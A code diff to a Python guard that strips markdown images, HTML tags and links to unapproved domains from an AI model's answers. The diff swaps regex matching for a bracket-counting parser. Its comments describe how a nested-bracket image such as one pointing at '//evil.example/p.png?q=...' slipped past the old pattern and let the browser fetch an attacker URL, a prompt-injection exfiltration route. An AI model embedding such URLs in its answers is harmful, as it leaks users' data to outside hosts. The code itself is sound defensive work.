@@ -30,7 +30,7 @@ from __future__ import annotations
 import re
 import secrets
 from dataclasses import dataclass
-from typing import Iterable, Sequence
+from typing import Callable, Iterable, Sequence
 from urllib.parse import urlparse
 
 # Each family is one way text can address the model instead of a reader. Strong
@@ -73,13 +73,8 @@ def injection_score(text: str) -> Screening:
     return Screening(bool(strong) or len(weak) >= 2, tuple(strong + weak))
 
 
-# Markdown allows balanced brackets in alt text ("![a [b] c](url)"), so one level of nesting is matched.
-_MD_IMAGE = re.compile(r"!\[(?:[^\[\]]|\[[^\[\]]*\])*\]\([^)]*\)")
 # Reference and shortcut images, "![x][r]", "![x][]" and "![r]", which load the URL of a "[r]: ..." line.
 _MD_REF_IMAGE = re.compile(r"!\[([^\]\n]*)\](?:\[([^\]\n]*)\])?")
-# CommonMark lets spaces and a line break come before the destination ("[x]( //evil.example/)"), and the
-# result is still a link, so the destination is read after any whitespace too.
-_MD_LINK = re.compile(r"\[([^\]]*)\]\(\s*([^)\s]+)[^)]*\)")
 # Every tag, opening or closing, whatever its name: a list of dangerous ones always misses some
 # (<video poster>, <svg><image href>, <form action>, <base href>, <meta refresh>, <td background>), and a
 # scheme relative URL in one ("//evil.example/x") is not caught by the bare URL pass. As in a browser, a
@@ -92,6 +87,71 @@ _MD_REF_DEF = re.compile(r"^[ ]{0,3}\[([^\]\n]+)\]:[ \t]*(<[^>\n]*>|\S+)[^\n]*$"
 
 
 _SCHEME = re.compile(r"([a-z][a-z0-9+.-]*):", re.I)
+
+
+def _escaped(text: str, i: int) -> bool:
+    """True if text[i] follows an odd number of backslashes, which makes it a literal character."""
+    n = 0
+    while i - n - 1 >= 0 and text[i - n - 1] == "\\":
+        n += 1
+    return n % 2 == 1
+
+
+def _closing(text: str, i: int, open_ch: str, close_ch: str) -> int:
+    """The index just past the bracket that closes the one at text[i], counting nested pairs and
+    skipping backslash escapes, or -1 when it is never closed."""
+    depth, j = 0, i
+    while j < len(text):
+        c = text[j]
+        if c == "\\":
+            j += 2
+            continue
+        if c == open_ch:
+            depth += 1
+        elif c == close_ch:
+            depth -= 1
+            if depth == 0:
+                return j + 1
+        j += 1
+    return -1
+
+
+def _destination(raw: str) -> str:
+    """The URL of an inline link: CommonMark allows spaces or a line break before it ("[x]( //evil/)"),
+    a title after it, and angle brackets around it."""
+    d = raw.strip()
+    if d.startswith("<") and ">" in d:
+        return d[1:d.index(">")]
+    return d.split()[0] if d else ""
+
+
+def _sub_inline(text: str, repl: Callable[[str, bool, str, str], str | None]) -> str:
+    """Calls repl(whole, is_image, label, destination) for every inline link and image, "[label](dest)"
+    and "![label](dest)", and puts what it returns in place (None leaves the text as it was).
+
+    Regular expressions cannot count brackets, and CommonMark allows balanced brackets in link text to
+    any depth: "![a [b [c]] d](//evil.example/p.png?q=...)" is still an image. A pattern that allowed
+    one level of nesting left it in the answer, and the browser fetched the URL."""
+    out, start, i = [], 0, 0
+    while (i := text.find("[", i)) >= 0:
+        end = _closing(text, i, "[", "]") if not _escaped(text, i) else -1
+        if end < 0 or end >= len(text) or text[end] != "(":
+            i += 1
+            continue
+        pend = _closing(text, end, "(", ")")
+        if pend < 0:
+            i += 1
+            continue
+        image = i > 0 and text[i - 1] == "!" and not _escaped(text, i - 1)
+        s = i - 1 if image else i
+        r = repl(text[s:pend], image, text[i + 1:end - 1], text[end + 1:pend - 1])
+        if r is None:
+            i += 1
+            continue
+        out += [text[start:s], r]
+        start = i = pend
+    out.append(text[start:])
+    return "".join(out)
 
 
 def _allowed(url: str, domains: Iterable[str]) -> bool:
@@ -126,16 +186,26 @@ def guard_answer(answer: str, allowed_domains: Sequence[str] = ()) -> tuple[str,
         removed.append(m.group(0))
         return ""
 
-    out = _MD_IMAGE.sub(drop, answer)
+    def image(whole: str, is_image: bool, label: str, dest: str) -> str | None:
+        if not is_image:
+            return None
+        removed.append(whole)
+        return ""
+
+    out = _sub_inline(answer, image)
     out = _HTML_TAG.sub(drop, out)
 
-    def link(m: re.Match) -> str:
-        if _allowed(m.group(2), allowed_domains):
-            return m.group(0)
-        removed.append(m.group(0))
-        return m.group(1)
+    def link(whole: str, is_image: bool, label: str, dest: str) -> str | None:
+        url = _destination(dest)
+        if is_image or not url:
+            return None
+        inner = _sub_inline(label, link)  # a link inside the link text is checked too
+        if _allowed(url, allowed_domains):
+            return "[" + inner + whole[1 + len(label):]
+        removed.append(whole)
+        return inner
 
-    out = _MD_LINK.sub(link, out)
+    out = _sub_inline(out, link)
 
     # Before the bare URL pass, which only knows URLs that start with a scheme or "www.": a scheme
     # relative "//evil.example/p.png?q=..." in a definition passed untouched, and "![x][r]" then
